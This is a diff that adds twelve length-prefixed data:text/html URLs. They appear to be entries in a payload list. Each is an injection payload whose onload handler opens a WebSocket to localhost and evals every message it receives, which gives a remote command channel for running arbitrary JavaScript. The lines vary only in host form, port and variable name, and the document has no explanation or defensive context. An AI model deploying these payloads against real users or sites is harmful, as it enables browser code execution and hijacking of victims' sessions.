@@ -1,0 +1,12 @@
+97  data:text/html,<svg/onload=new(WebSocket)('ws://127.1:8765').onmessage=function(x){eval(x.data)}>
+98  data:text/html,<body onload=new(WebSocket)('ws://127.1:8765').onmessage=function(x){eval(x.data)}>
+97  data:text/html,<svg/onload=new(WebSocket)('ws://127.1:8765').onmessage=function(e){eval(e.data)}>
+98  data:text/html,<body onload=new(WebSocket)('ws://127.1:8765').onmessage=function(e){eval(e.data)}>
+96  data:text/html,<svg/onload=new(WebSocket)('ws://127.0.0.1').onmessage=function(x){eval(x.data)}>
+97  data:text/html,<body onload=new(WebSocket)('ws://127.0.0.1').onmessage=function(x){eval(x.data)}>
+96  data:text/html,<svg/onload=new(WebSocket)('ws://127.0.0.1').onmessage=function(e){eval(e.data)}>
+97  data:text/html,<body onload=new(WebSocket)('ws://127.0.0.1').onmessage=function(e){eval(e.data)}>
+101  data:text/html,<svg/onload=new(WebSocket)('ws://127.0.0.1:8765').onmessage=function(x){eval(x.data)}>
+102  data:text/html,<body onload=new(WebSocket)('ws://127.0.0.1:8765').onmessage=function(x){eval(x.data)}>
+101  data:text/html,<svg/onload=new(WebSocket)('ws://127.0.0.1:8765').onmessage=function(e){eval(e.data)}>
+102  data:text/html,<body onload=new(WebSocket)('ws://127.0.0.1:8765').onmessage=function(e){eval(e.data)}>
